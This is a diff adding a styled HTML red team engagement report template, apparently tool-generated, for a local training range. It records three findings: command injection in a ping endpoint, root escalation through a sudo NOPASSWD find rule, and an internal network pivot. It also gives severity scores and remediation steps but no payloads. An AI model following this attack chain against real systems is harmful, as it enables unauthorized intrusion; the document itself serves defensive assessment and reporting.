+  h2{font-size:20px}
+  .report-section h2:before{min-width:28px;height:26px;font-size:12px}
+}
+@media (prefers-reduced-motion:reduce){
+  html{scroll-behavior:auto}
+}
+@media print{
+  html,html[data-theme="dark"],html[data-theme="light"],body{
+    color-scheme:light;
+    --ink:#111827;--ink-2:#1f2937;--muted:#4b5563;--line:#c7ced6;--line-strong:#9aa5b1;
+    --bg:#fff;--paper:#fff;--paper-2:#f7f9fc;--navy:#0f1d2e;--navy-2:#17324d;--accent:#000;
+    --critical:#9f1239;--critical-bg:#fff1f2;--critical-strong:#9f1239;
+    --high:#9a3412;--high-bg:#fff7ed;--high-strong:#9a3412;
+    --medium:#6b4600;--medium-bg:#fffbeb;--medium-strong:#6b4600;
+    --low:#1e40af;--low-bg:#eff6ff;--low-strong:#1e40af;
+    --info:#374151;--info-bg:#f3f4f6;--info-strong:#374151;
+    --ok:#166534;--ok-bg:#f0fdf4;
+  }
+  body{background:#fff;color:#000;font-size:10.5pt;line-height:1.45}
+  .no-print,.toc,.skip-link,.theme-toggle,button.copy{display:none!important}
+  .report-shell{display:block;max-width:none;padding:0;margin:0}
+  .report-body{min-width:0}
+  .cover{background:#fff!important;color:#000!important;border:0;border-bottom:2px solid #000;border-radius:0;box-shadow:none;padding:0 0 12pt;margin:0 0 12pt;break-after:page}
+  .cover:after{display:none}
+  .cover-date,.cover .lede,.eyebrow,.risk-note{color:#333!important}
+  .classification{background:#fff!important;color:#000!important;border:1px solid #000}
+  .draft-banner{background:#fff!important;color:#000!important;border:1px solid #000}
+  .cover-meta>div,.doc-control,.doc-control .meta-grid>div{border-color:#bbb!important}
+  .cover-meta dt,.doc-control-title,.doc-control .meta-grid dt{color:#444!important}
+  .cover-meta dd,.doc-control .meta-grid dd{color:#000!important}
+  .doc-control{background:#fff!important}
+  main{box-shadow:none;border-radius:0;padding:0;background:#fff}
+  .report-section{margin:0 0 12pt;padding-top:0;border-top:0}
+  .report-section.major{break-before:page}
+  main>.report-section:first-child{break-before:avoid}
+  .report-section+.report-section{border-top:0}
+  h2,h3,h4{break-after:avoid;page-break-after:avoid;color:#000}
+  h2{font-size:17pt;border-bottom:1.5pt solid #000;padding-bottom:4pt}
+  h3{font-size:13pt}
+  p,li{max-width:none;orphans:3;widows:3}
+  a{color:#000;text-decoration:underline}
+  .table-wrap{overflow:visible;border:1px solid #888;break-inside:auto;border-radius:0}
+  .data-table{width:100%!important;min-width:0!important;table-layout:fixed;font-size:8pt}
+  .data-table.audit-table{width:100%!important;min-width:0!important}
+  .data-table.audit-table td{max-width:none}
+  .data-table thead{display:table-header-group}
+  .data-table th,.data-table td{padding:3pt 4pt;word-break:break-word}
+  .data-table thead th{position:static;background:#eee!important}
+  .finding,.evidence-card,.plan-card,.timeline>li,.approval-card,.kpi,.callout,.gallery figure,.cvss-breakdown{break-inside:avoid;page-break-inside:avoid}
+  .finding{box-shadow:none}
+  .card,.dashboard-panel,.risk-card,.evidence-card,.plan-card,.approval-card,.kpi,.callout{background:#fff!important}
+  .risk-card{background:#fff!important;color:#000!important;border:1px solid #000}
+  .risk-value,.risk-posture{color:#000!important}
+  .risk-value span,.kicker{color:#444!important}
+  .risk-meter{border:1px solid #000;background:#fff}
+  .risk-meter span{background:#000}
+  .severity-bar{border:1px solid #555}
+  .coverage-row .bar{border:1px solid #777;background:#fff}
+  .coverage-row .bar span{background:#555}
+  .tiles,.dashboard{grid-template-columns:repeat(2,minmax(0,1fr))}
+  .gallery{grid-template-columns:repeat(2,minmax(0,1fr));gap:10pt}
+  .gallery img{max-height:100mm;object-fit:contain}
+  pre{background:#f3f4f6!important;color:#000!important;border:1px solid #999;white-space:pre-wrap;overflow:visible;font-size:8pt}
+  code{background:#f3f4f6!important;color:#000!important;border-color:#ccc}
+  .tag{color:#444}
+  .badge{border:1px solid #555!important;color:#000!important;background:#fff!important}
+  .sev-critical{background:var(--critical-bg)!important;color:var(--critical)!important}
+  .sev-high{background:var(--high-bg)!important;color:var(--high)!important}
+  .sev-medium{background:var(--medium-bg)!important;color:var(--medium)!important}
+  .sev-low{background:var(--low-bg)!important;color:var(--low)!important}
+  .sev-info{background:var(--info-bg)!important;color:var(--info)!important}
+  .severity-bar .sev-critical{background:#9f1239!important}
+  .severity-bar .sev-high{background:#9a3412!important}
+  .severity-bar .sev-medium{background:#6b4600!important}
+  .severity-bar .sev-low{background:#1e40af!important}
+  .severity-bar .sev-info{background:#374151!important}
+  *{-webkit-print-color-adjust:exact!important;print-color-adjust:exact!important}
+  .print-header{display:flex;position:fixed;top:0;left:0;right:0;align-items:center;justify-content:space-between;gap:8pt;font-size:7.5pt;letter-spacing:.08em;text-transform:uppercase;color:#333;border-bottom:.5pt solid #999;padding:0 0 3pt;background:#fff}
+  .print-footer{display:block;position:fixed;bottom:0;left:0;right:0;font-size:7.5pt;color:#333;border-top:.5pt solid #999;padding:3pt 0 0;background:#fff}
+  .print-footer .page-of:after{content:"Page " counter(page) " of " counter(pages)}
+  .data-bar{border:.5pt solid #777;background:#fff}
+  .data-bar>span{background:#444!important}
+  .status-tag{border:1px solid #555!important;background:#fff!important;color:#000!important}
+  .logo-box{border:2pt dashed #000;background:#fff}
+  .logo-box .logo-token{color:#333}
+  .template-warning{background:#fff!important;color:#000!important;border:2pt dashed #000}
+}
+@page{size:A4;margin:18mm 16mm 20mm}
+</style>
+</head>
+<body>
+<a class="skip-link" href="#main">Skip to content</a>
+<div class="print-header" aria-hidden="true"><span>[COMPANY NAME]</span><span>CONFIDENTIAL · [REPORT VERSION]</span></div>
+<div class="report-shell">
+<header class="cover" id="top">
+<div class="cover-top"><span class="classification">CONFIDENTIAL</span><span class="cover-date">2026-11-27</span></div>
+<div class="logo-box" role="img" aria-label="Company logo"><span class="logo-token">[COMPANY LOGO]</span></div>
+<p class="eyebrow">Red Team Engagement Report</p>
+<h1>DEFAULT mode — exploit/privesc/lateral/post</h1>
+<p class="lede">Security assessment report generated from recorded engagement evidence.</p>
+
+<dl class="cover-meta">
+<div><dt>Client</dt><dd>Local training range</dd></div><div><dt>Engagement ID</dt><dd>RT-20261127-F11C</dd></div><div><dt>Report date</dt><dd>2026-11-27</dd></div><div><dt>Mode</dt><dd>Standard</dd></div><div><dt>Status</dt><dd>completed</dd></div><div><dt>Progress</dt><dd>100%</dd></div><div><dt>Authorized entries</dt><dd>1</dd></div><div><dt>Classification</dt><dd>CONFIDENTIAL</dd></div>
+</dl>
+<div class="doc-control"><h2 class="doc-control-title">Document control</h2>
+<dl class="meta-grid"><div><dt>Company name</dt><dd>[COMPANY NAME]</dd></div><div><dt>Prepared by</dt><dd>[PREPARED BY]</dd></div><div><dt>Reviewed by</dt><dd>[REVIEWED BY]</dd></div><div><dt>Contact</dt><dd>[CONTACT]</dd></div><div><dt>Website</dt><dd>[WEBSITE]</dd></div><div><dt>Report version</dt><dd>[REPORT VERSION]</dd></div><div><dt>Classification</dt><dd>[CLASSIFICATION]</dd></div><div><dt>Distribution</dt><dd>[DISTRIBUTION]</dd></div><div><dt>Report ID</dt><dd>[REPORT ID]</dd></div><div><dt>Authorization date</dt><dd>[AUTHORIZATION DATE]</dd></div><div><dt>Client sign-off</dt><dd>[CLIENT SIGN-OFF]</dd></div><div><dt>Prepared for</dt><dd>Local training range</dd></div><div><dt>Generated by</dt><dd>2026-11-27 15:09Z</dd></div></dl>
+</div>
+</header>
+<aside class="toc no-print" aria-label="Contents">
+<div class="toc-inner">
+<p class="toc-title">Contents</p>
+<details class="toc-details" open>
+<summary>Contents</summary>
+<nav aria-label="Contents"><ol class="toc-list"><li><a href="#summary" data-toc>1. Executive Summary</a><ol class="toc-sublist"><li><a href="#objective" data-toc>1.1 Objective</a></li><li><a href="#verdict" data-toc>1.2 Overall risk in business terms</a></li><li><a href="#business-issues" data-toc>1.3 Top three business issues</a></li><li><a href="#fix-first" data-toc>1.4 What to fix first</a></li><li><a href="#exec-coverage" data-toc>1.5 Coverage and limitations</a></li><li><a href="#signoff" data-toc>1.6 Sign-off</a></li><li><a href="#top-findings" data-toc>1.7 Top findings</a></li></ol></li><li><a href="#scope" data-toc>2. Scope &amp; Authorization</a></li><li><a href="#methodology" data-toc>3. Methodology</a><ol class="toc-sublist"><li><a href="#coverage" data-toc>3.1 Coverage</a></li></ol></li><li><a href="#risk" data-toc>4. Risk Posture</a><ol class="toc-sublist"><li><a href="#severity-chart" data-toc>4.1 Findings by severity</a></li><li><a href="#cvss-bands" data-toc>4.2 CVSS v3.1 / NIST severity bands</a></li><li><a href="#coverage-summary" data-toc>4.3 Coverage summary</a></li><li><a href="#remediation-priority" data-toc>4.4 Remediation priority</a></li></ol></li><li><a href="#compliance" data-toc>5. Compliance Mapping</a><ol class="toc-sublist"><li><a href="#owasp-checklist" data-toc>5.1 OWASP Top 10 2021 checklist</a></li></ol></li><li><a href="#findings" data-toc>6. Findings</a><ol class="toc-sublist"><li><a href="#findings-register" data-toc>6.1 Findings register</a></li><li><a href="#findings-detail" data-toc>6.2 Finding detail</a></li><li><a href="#remediation" data-toc>6.3 Remediation &amp; retest plan</a></li><li><a href="#retest" data-toc>6.4 Retest &amp; closure</a></li></ol></li><li><a href="#evidence" data-toc>7. Evidence register</a></li><li><a href="#tools" data-toc>8. Appendix — Tool inventory</a></li><li><a href="#disclaimer" data-toc>9. Authorization Disclaimer</a></li></ol></nav>
+</details>
+<div class="toc-actions">
+<button type="button" id="theme-toggle">Switch theme</button>
+<button type="button" id="print-report">Print / save as PDF</button>
+</div>
+</div>
+</aside>
+<main id="main" class="report-body">
+<div class="brand-bar"><span class="brand-name">[COMPANY NAME]</span><span class="brand-meta"><span>CONFIDENTIAL</span><span>Report version: [REPORT VERSION]</span><span>Report ID: [REPORT ID]</span></span></div>
+<section id="summary" class="report-section major">
+<h2>Executive Summary</h2>
+<p class="lede">This report covers engagement DEFAULT mode — exploit/privesc/lateral/post for Local training range. Testing ran from 2026-11-27 to 2026-11-27 in Standard mode against 1 authorized scope entries. It was generated from the recorded engagement state only.</p>
+<h3 id="objective">Objective</h3>
+<ul><li>Prove exploitation, privilege escalation, lateral movement and post-exploitation end-to-end</li></ul>
+<h3 id="verdict">Overall risk in business terms</h3>
+<p class="lede">Immediate action is required. Confirmed, exploitable weaknesses could expose customer data, accounts or business operations.</p>
+<h3 id="business-issues">Top three business issues</h3>
+<div class="exec-grid"><article class="exec-card sev-critical">
+<h4>nd_mwyze8zm0faaxk — OS command injection in /ping?host= (unauthenticated RCE)</h4>
+<div class="badges"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Critical</span><span class="badge">CVSS 9.8</span></div>
+<p><strong>Business impact:</strong> No business impact statement was recorded for this finding.</p>
+</article><article class="exec-card sev-high">
+<h4>nd_mwyzfk7s06tu9p — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</h4>
+<div class="badges"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>High</span><span class="badge">CVSS 7.8</span></div>
+<p><strong>Business impact:</strong> No business impact statement was recorded for this finding.</p>
+</article><article class="exec-card sev-medium">
+<h4>nd_mwyzg3be176uvu — Internal service exposure via command-injection pivot to internal:8080</h4>
+<div class="badges"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Medium</span><span class="badge">CVSS 4.9</span></div>
+<p><strong>Business impact:</strong> No business impact statement was recorded for this finding.</p>
+</article></div>
+<h3 id="fix-first">What to fix first</h3>
+<ol class="fix-first"><li>nd_mwyze8zm0faaxk — OS command injection in /ping?host= (unauthenticated RCE): Never interpolate user input into a shell. Use an allow-list of hosts and a direct exec of the ping binary with argument arrays (no shell=True), or better an in-process ICMP/TCP check. Add authn/authz on the endpoint, disable the diagnostic in production, and log/alert on metacharacters. (recommended target: 24 hours)</li><li>nd_mwyzfk7s06tu9p — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins): Remove the NOPASSWD find rule. Never allow interpreters or tools with -exec/editor escapes in sudoers; if a diagnostic is required, grant a tight wrapper script with fixed arguments. Enforce Cmnd_Alias allow-lists, log sudo, and monitor for GTFOBins patterns. (recommended target: 7 days)</li><li>nd_mwyzg3be176uvu — Internal service exposure via command-injection pivot to internal:8080: Segment the lab/production network so DMZ entry hosts cannot initiate arbitrary connections to internal management/service networks (deny by default egress, explicit allow-lists). Require authentication on internal services, prefer mTLS, and remove diagnostic command execution endpoints entirely so a web compromise is not a network pivot. (recommended target: 30 days)</li></ol>
+<h3 id="exec-coverage">Coverage and limitations</h3>
+<p>Phases completed: 9 of 9 (100%). WSTG checks tested: 3. Findings with evidence: 3 of 3 (100%).</p>
+<p class="tag">No limitation was recorded for this engagement.</p>
+<div class="signoff" id="signoff"><h3>Sign-off</h3><p>Prepared by [PREPARED BY] · Reviewed by [REVIEWED BY] · Client sign-off: [CLIENT SIGN-OFF]</p></div>
+<div class="dashboard">
+<section class="risk-card" aria-label="Risk index (0–100)">
+<p class="kicker">Risk index (0–100)</p>
+<p class="risk-value">48<span>/100</span></p>
+<div class="risk-meter" role="img" aria-label="Risk index (0–100): 48 / 100"><span style="width:48%"></span></div>
+<p class="risk-posture">Critical</p>
+<p class="risk-note">The risk index is an additive triage aid: critical 25, high 15, medium 8, low 3 and informational 1 point per finding, capped at 100. It is derived from recorded findings and is not a CVSS score.</p>
+</section>
+<div class="tiles"><div class="kpi"><span class="kpi-label">Findings</span><strong class="kpi-value">3</strong></div><div class="kpi tone-ok"><span class="kpi-label">Verified</span><strong class="kpi-value">3</strong></div><div class="kpi tone-critical"><span class="kpi-label">Exploited</span><strong class="kpi-value">0</strong></div><div class="kpi"><span class="kpi-label">Average CVSS</span><strong class="kpi-value">7.5</strong></div><div class="kpi"><span class="kpi-label">Evidence records</span><strong class="kpi-value">10</strong></div></div>
+<div class="dashboard-panel severity-panel">
+<h3>Severity mix</h3>
+<div class="severity-bar" role="img" aria-label="Severity mix"><span class="segment sev-critical" style="width:33.3%" title="Critical: 1"><span class="sr-only">Critical: 1</span></span><span class="segment sev-high" style="width:33.3%" title="High: 1"><span class="sr-only">High: 1</span></span><span class="segment sev-medium" style="width:33.3%" title="Medium: 1"><span class="sr-only">Medium: 1</span></span><span class="segment sev-low" style="width:0%" title="Low: 0"><span class="sr-only">Low: 0</span></span><span class="segment sev-info" style="width:0%" title="Informational: 0"><span class="sr-only">Informational: 0</span></span></div>
+<div class="severity-tiles"><div class="sev-tile sev-critical"><span class="sev-tile-label">Critical</span><strong>1</strong><span class="tag">33%</span></div><div class="sev-tile sev-high"><span class="sev-tile-label">High</span><strong>1</strong><span class="tag">33%</span></div><div class="sev-tile sev-medium"><span class="sev-tile-label">Medium</span><strong>1</strong><span class="tag">33%</span></div><div class="sev-tile sev-low"><span class="sev-tile-label">Low</span><strong>0</strong><span class="tag">0%</span></div><div class="sev-tile sev-info"><span class="sev-tile-label">Informational</span><strong>0</strong><span class="tag">0%</span></div></div>
+</div>
+<div class="dashboard-panel coverage-panel">
+<h3>Coverage and evidence</h3>
+<div class="coverage-row">
+<span class="coverage-label">Phases completed</span>
+<span class="coverage-value">9 of 9 · 100%</span>
+<span class="bar" role="img" aria-label="Phases completed: 9 of 9 · 100%"><span style="width:100%"></span></span></div>
+<div class="coverage-row">
+<span class="coverage-label">WSTG checks tested</span>
+<span class="coverage-value">3 · 3%</span>
+<span class="bar" role="img" aria-label="WSTG checks tested: 3 · 3%"><span style="width:3%"></span></span></div>
+<div class="coverage-row">
+<span class="coverage-label">Findings with evidence</span>
+<span class="coverage-value">3 of 3 · 100%</span>
+<span class="bar" role="img" aria-label="Findings with evidence: 3 of 3 · 100%"><span style="width:100%"></span></span></div>
+<p class="tag">10 records · 10 KB</p>
+</div>
+<div class="dashboard-panel attack-panel">
+<h3>Recorded attack path</h3>
+<ol class="attack-path"><li><a href="#finding-nd_mwyze8zm0faaxk">nd_mwyze8zm0faaxk — OS command injection in /ping?host= (unauthenticated RCE)</a> <span class="tag">http://192.168.100.101:8081/ping</span></li><li><a href="#finding-nd_mwyzfk7s06tu9p">nd_mwyzfk7s06tu9p — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</a> <span class="tag">host entry (192.168.100.101)</span></li><li><a href="#finding-nd_mwyzg3be176uvu">nd_mwyzg3be176uvu — Internal service exposure via command-injection pivot to internal:8080</a> <span class="tag">http://192.168.100.101:8081/ping (pivot host entry)</span></li></ol>
+</div>
+</div>
+<div class="prose">
+<p>3 findings were recorded: 1 critical, 1 high, 1 medium, 0 low and 0 informational.</p>
+<p>Overall risk posture is Critical. Average CVSS score: 7.5. Findings with exploitation evidence: 0.</p>
+<p>Evidence vault: 10 records, 10 KB total.</p>
+</div>
+<h3 id="top-findings">Top findings</h3>
+<p>The five highest-risk findings are listed below; full detail is in the findings section.</p>
+<div class="table-wrap" role="region" aria-label="Top findings" tabindex="0"><table class="data-table findings-register"><caption>Top findings</caption><thead><tr><th scope="col">#</th><th scope="col">ID</th><th scope="col">Title</th><th scope="col">Severity</th><th scope="col">CVSS score</th><th scope="col">Asset</th></tr></thead><tbody><tr><td data-label="#">1</td><td data-label="ID">nd_mwyze8zm0faaxk</td><td data-label="Title">OS command injection in /ping?host= (unauthenticated RCE)</td><td data-label="Severity"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Critical</span></td><td data-label="CVSS score">9.8</td><td data-label="Asset">http://192.168.100.101:8081/ping</td></tr><tr><td data-label="#">2</td><td data-label="ID">nd_mwyzfk7s06tu9p</td><td data-label="Title">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</td><td data-label="Severity"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>High</span></td><td data-label="CVSS score">7.8</td><td data-label="Asset">host entry (192.168.100.101)</td></tr><tr><td data-label="#">3</td><td data-label="ID">nd_mwyzg3be176uvu</td><td data-label="Title">Internal service exposure via command-injection pivot to internal:8080</td><td data-label="Severity"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Medium</span></td><td data-label="CVSS score">4.9</td><td data-label="Asset">http://192.168.100.101:8081/ping (pivot host entry)</td></tr></tbody></table></div>
+
+</section>
+<section id="scope" class="report-section major">
+<h2>Scope &amp; Authorization</h2>
+<p>Only the targets, CIDR ranges and domains listed below were tested. Every listed exclusion was honored.</p><p>The client confirmed the Rules of Engagement before any active testing. The authorization below applies to engagement RT-20261127-F11C.</p>
+<div class="card-grid">
+<article class="card"><h3>Rules of Engagement</h3>
+<dl class="meta-grid"><div><dt>Rules of Engagement</dt><dd>Accepted</dd></div><div><dt>Accepted at</dt><dd>2026-11-27 12:51Z</dd></div><div><dt>Client</dt><dd>Local training range</dd></div><div><dt>Contact</dt><dd>Not recorded</dd></div><div><dt>Start date</dt><dd>Not recorded</dd></div><div><dt>End date</dt><dd>Not recorded</dd></div><div class="wide"><dt>Notes</dt><dd>Not recorded</dd></div></dl></article>
+<article class="card"><h3>Authorized scope</h3><p class="tag">Authorized scope entries: 1.</p><div class="scope-group"><h4>Targets (1)</h4><ul class="chip-list"><li><code>http://192.168.100.101:8081/</code></li></ul></div><div class="scope-group"><h4>CIDR ranges (0)</h4><p class="tag">—</p></div><div class="scope-group"><h4>Domains (0)</h4><p class="tag">—</p></div></article>
+<article class="card"><h3>Exclusions</h3><p class="tag">—</p><p class="tag">Exclusions are treated as out of scope for all tools and OSINT lookups.</p></article>
+</div>
+
+</section>
+<section id="methodology" class="report-section major">
+<h2>Methodology</h2>
+<p>The engagement followed the PTES phase model. Phase status and elapsed time are derived from the recorded phase timestamps; no estimated values are reported.</p><p class="tag">Structure: PTES phases, CVSS v3.1 severity and vector metrics, OWASP Top 10 2021, OWASP WSTG and CWE identifiers. PCI DSS v4.0 and ISO/IEC 27001:2022 controls appear only where tags were recorded on a finding.</p>
+
+<h3 id="coverage">Coverage</h3><p>Overall WSTG coverage: 3%.</p>
+<p>Coverage by phase:</p><div class="coverage-matrix"><div class="coverage-row">
+<span class="coverage-label">Pre-engagement</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="Pre-engagement: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Reconnaissance</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="Reconnaissance: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Enumeration</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="Enumeration: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Vulnerability analysis</span>
+<span class="coverage-value">1%</span>
+<span class="bar" role="img" aria-label="Vulnerability analysis: 1%"><span style="width:1%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Exploitation</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="Exploitation: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Privilege escalation</span>
+<span class="coverage-value">1%</span>
+<span class="bar" role="img" aria-label="Privilege escalation: 1%"><span style="width:1%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Lateral movement</span>
+<span class="coverage-value">1%</span>
+<span class="bar" role="img" aria-label="Lateral movement: 1%"><span style="width:1%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Post-exploitation</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="Post-exploitation: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">Reporting</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="Reporting: 0%"><span style="width:0%"></span></span></div></div>
+<p>Coverage by OWASP family:</p><div class="coverage-matrix"><div class="coverage-row">
+<span class="coverage-label">A01 Broken Access Control</span>
+<span class="coverage-value">1%</span>
+<span class="bar" role="img" aria-label="A01 Broken Access Control: 1%"><span style="width:1%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A02 Cryptographic Failures</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A02 Cryptographic Failures: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A03 Injection</span>
+<span class="coverage-value">1%</span>
+<span class="bar" role="img" aria-label="A03 Injection: 1%"><span style="width:1%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A04 Insecure Design</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A04 Insecure Design: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A05 Security Misconfiguration</span>
+<span class="coverage-value">1%</span>
+<span class="bar" role="img" aria-label="A05 Security Misconfiguration: 1%"><span style="width:1%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A06 Vulnerable and Outdated Components</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A06 Vulnerable and Outdated Components: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A07 Identification and Authentication Failures</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A07 Identification and Authentication Failures: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A08 Software and Data Integrity Failures</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A08 Software and Data Integrity Failures: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A09 Security Logging and Monitoring Failures</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A09 Security Logging and Monitoring Failures: 0%"><span style="width:0%"></span></span></div><div class="coverage-row">
+<span class="coverage-label">A10 Server-Side Request Forgery (SSRF)</span>
+<span class="coverage-value">0%</span>
+<span class="bar" role="img" aria-label="A10 Server-Side Request Forgery (SSRF): 0%"><span style="width:0%"></span></span></div></div>
+<p>Tested WSTG checks: WSTG-ATHN-02, WSTG-CONF-01, WSTG-INPV-12.</p><ul class="chip-list"><li><code>WSTG-ATHN-02</code></li><li><code>WSTG-CONF-01</code></li><li><code>WSTG-INPV-12</code></li></ul>
+</section>
+<section id="risk" class="report-section major">
+<h2>Risk Posture</h2>
+<p>Finding counts by severity band. CVSS v3.1 bands are used for the mapping.</p>
+<dl class="meta-grid"><div><dt>Risk index</dt><dd>48 / 100</dd></div><div><dt>Highest CVSS</dt><dd>9.8</dd></div><div><dt>Average CVSS score</dt><dd>7.5</dd></div></dl>
+<h3 id="severity-chart">Findings by severity</h3>
+<p class="tag">Counts and share of all recorded findings. Bars are scaled to the largest severity band.</p>
+<div class="table-wrap" role="region" aria-label="Findings by severity" tabindex="0"><table class="data-table risk-table"><caption>Findings by severity</caption><thead><tr><th scope="col">Severity</th><th scope="col">CVSS score</th><th scope="col">Count</th><th scope="col">Share</th><th scope="col">Distribution</th><th scope="col">Findings</th></tr></thead><tbody><tr><td data-label="Severity"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Critical</span></td><td data-label="CVSS score">9.0 – 10.0</td><td data-label="Count">1</td><td data-label="Share">33.3%</td><td data-label="Distribution"><span class="data-bar sev-critical" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Findings">nd_mwyze8zm0faaxk</td></tr><tr><td data-label="Severity"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>High</span></td><td data-label="CVSS score">7.0 – 8.9</td><td data-label="Count">1</td><td data-label="Share">33.3%</td><td data-label="Distribution"><span class="data-bar sev-high" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Findings">nd_mwyzfk7s06tu9p</td></tr><tr><td data-label="Severity"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Medium</span></td><td data-label="CVSS score">4.0 – 6.9</td><td data-label="Count">1</td><td data-label="Share">33.3%</td><td data-label="Distribution"><span class="data-bar sev-medium" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Findings">nd_mwyzg3be176uvu</td></tr><tr><td data-label="Severity"><span class="badge sev-low"><span class="sev-dot" aria-hidden="true"></span>Low</span></td><td data-label="CVSS score">0.1 – 3.9</td><td data-label="Count">0</td><td data-label="Share">0%</td><td data-label="Distribution"><span class="data-bar sev-low" role="img" aria-label="0%"><span style="width:0%"></span></span></td><td data-label="Findings">None</td></tr><tr><td data-label="Severity"><span class="badge sev-info"><span class="sev-dot" aria-hidden="true"></span>Informational</span></td><td data-label="CVSS score">0.0</td><td data-label="Count">0</td><td data-label="Share">0%</td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td><td data-label="Findings">None</td></tr></tbody></table></div>
+<h3 id="cvss-bands">CVSS v3.1 / NIST severity bands</h3>
+<p class="tag">Band counts use recorded CVSS v3.1 base scores. Findings without a recorded score are counted separately and are never assigned to a band.</p>
+<div class="table-wrap" role="region" aria-label="CVSS v3.1 / NIST severity bands" tabindex="0"><table class="data-table cvss-table"><caption>CVSS v3.1 / NIST severity bands</caption><thead><tr><th scope="col">Band</th><th scope="col">CVSS range</th><th scope="col">Findings</th><th scope="col">Share</th><th scope="col">Distribution</th></tr></thead><tbody><tr><td data-label="Band">None</td><td data-label="CVSS range">0.0</td><td data-label="Findings">0</td><td data-label="Share">0%</td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Band">Low</td><td data-label="CVSS range">0.1 – 3.9</td><td data-label="Findings">0</td><td data-label="Share">0%</td><td data-label="Distribution"><span class="data-bar sev-low" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Band">Medium</td><td data-label="CVSS range">4.0 – 6.9</td><td data-label="Findings">1</td><td data-label="Share">33.3%</td><td data-label="Distribution"><span class="data-bar sev-medium" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td></tr><tr><td data-label="Band">High</td><td data-label="CVSS range">7.0 – 8.9</td><td data-label="Findings">1</td><td data-label="Share">33.3%</td><td data-label="Distribution"><span class="data-bar sev-high" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td></tr><tr><td data-label="Band">Critical</td><td data-label="CVSS range">9.0 – 10.0</td><td data-label="Findings">1</td><td data-label="Share">33.3%</td><td data-label="Distribution"><span class="data-bar sev-critical" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td></tr></tbody></table></div>
+<p class="tag">Total: 3. No CVSS score recorded: 0.</p>
+<h3 id="coverage-summary">Coverage summary</h3>
+<div class="table-wrap" role="region" aria-label="Coverage summary" tabindex="0"><table class="data-table coverage-table"><caption>Coverage summary</caption><thead><tr><th scope="col">Metric</th><th scope="col">Value</th></tr></thead><tbody><tr><td data-label="Metric">Phases completed</td><td data-label="Value">9 of 9 (100%)</td></tr><tr><td data-label="Metric">WSTG checks tested</td><td data-label="Value">3 · 3%</td></tr><tr><td data-label="Metric">Findings with evidence</td><td data-label="Value">3 of 3 findings</td></tr><tr><td data-label="Metric">Evidence records</td><td data-label="Value">10</td></tr></tbody></table></div>
+<h3 id="remediation-priority">Remediation priority</h3>
+<div class="table-wrap" role="region" aria-label="Remediation priority" tabindex="0"><table class="data-table priority-table"><caption>Remediation priority</caption><thead><tr><th scope="col">Priority</th><th scope="col">Findings</th></tr></thead><tbody><tr><td data-label="Priority">P1</td><td data-label="Findings">2</td></tr><tr><td data-label="Priority">P2</td><td data-label="Findings">1</td></tr><tr><td data-label="Priority">P3</td><td data-label="Findings">0</td></tr><tr><td data-label="Priority">P4</td><td data-label="Findings">0</td></tr></tbody></table></div>
+<p class="tag">Priorities are recommended targets derived from recorded severity, not client-agreed SLAs.</p>
+<p>Average CVSS score: 7.5. Assets observed: 0.</p>
